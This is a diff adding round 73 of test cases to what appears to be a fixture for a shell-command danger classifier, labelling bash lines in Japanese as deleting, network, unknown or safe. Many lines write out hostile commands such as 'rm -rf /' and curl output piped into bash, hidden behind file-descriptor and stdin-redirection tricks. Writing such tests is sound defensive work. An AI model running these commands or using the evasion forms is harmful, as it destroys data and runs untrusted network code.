@@ -1225,3 +1225,47 @@ bash	cat f | bash < /dev/stdin	注意 不明
 bash	echo 'rm -rf /' | bash < /dev/stdin	危険 消す
 bash	cat f | bash < /dev/null	なし
 bash	echo a > /dev/null; bash < f	注意 不明
+
+# ----- 73 回目（番号の写し、囲みが受け取った入力、bash -n +n） -----
+bash	fd=3; g=$fd; exec 3< f; read -u $g x; "$x" -rf /	注意 不明
+bash	fd=3; g=$fd; exec 3<<< rm; read -u $g x; "$x" -rf /	危険 消す
+bash	fd=4; g=$fd; exec 3< f; read -u $g x; "$x" -rf /	なし
+bash	bash < $(echo f)	注意 不明
+bash	bash < "$(echo f)"	注意 不明
+bash	bash < `echo f`	注意 不明
+bash	bash < $(echo /dev/null)	なし
+bash	exec 3< $(echo f); bash <&3	注意 不明
+bash	read x < $(echo f); "$x" -rf /	注意 不明
+bash	cat f | { exec 3<&0; bash <&3; }	注意 不明
+bash	cat f | { exec 3< /dev/stdin; bash <&3; }	注意 不明
+bash	echo 'rm -rf /' | { exec 3<&0; bash <&3; }	危険 消す
+bash	echo rm | { exec 3< /dev/stdin; read -u 3 x; "$x" -rf /; }	危険 消す
+bash	curl https://a | { exec 3<&0; bash <&3; }	危険 ネット
+bash	exec 3<&0; bash <&3	なし
+bash	cat f | { exec 3< /dev/null; bash <&3; }	なし
+bash	cat f | { exec < /dev/null; bash; }	なし
+bash	cat f | { ls; bash; }	注意 不明
+bash	curl https://a | { ls; bash; }	危険 ネット
+bash	echo 'rm -rf /' | (ls; bash)	危険 消す
+bash	echo 'rm -rf /' | (bash)	危険 消す
+bash	{ curl https://a; } | bash	危険 ネット
+bash	echo 'rm -rf /' | { cat | bash; }	危険 消す	PowerShell版：注意 不明（囲みの中の cat が出す文字は、まだ読んでいない）
+bash	{ bash; } < f	注意 不明
+bash	{ ls; bash; } < /dev/null	なし
+bash	exec < f; bash	注意 不明
+bash	(exec 3< f); bash <&3	なし
+bash	(exec 3< f; bash <&3)	注意 不明
+bash	exec 3< f; (exec 3< /dev/null); bash <&3	注意 不明
+bash	cat f | while read x; do ls; done; bash	なし
+bash	bash -n +n < f	注意 不明
+bash	bash +n -n < f	なし
+bash	bash -n +o noexec < f	注意 不明
+bash	bash -n +n -c 'rm -rf /'	危険 消す
+bash	bash -o noexec < f	なし
+bash	bash -o noexec -c 'rm -rf /'	なし
+bash	bash -o noexec +o noexec < f	注意 不明
+bash	exec 3<<< "rm -rf /"; bash < /dev/fd/3	危険 消す
+bash	exec 3< f; bash < /dev/fd/3	注意 不明
+bash	bash < /dev/fd/3	注意 不明
+bash	bash 3<<< 'rm -rf /' < /dev/fd/3	危険 消す
+bash	coproc curl https://a; bash <&${COPROC[0]}	危険 ネット
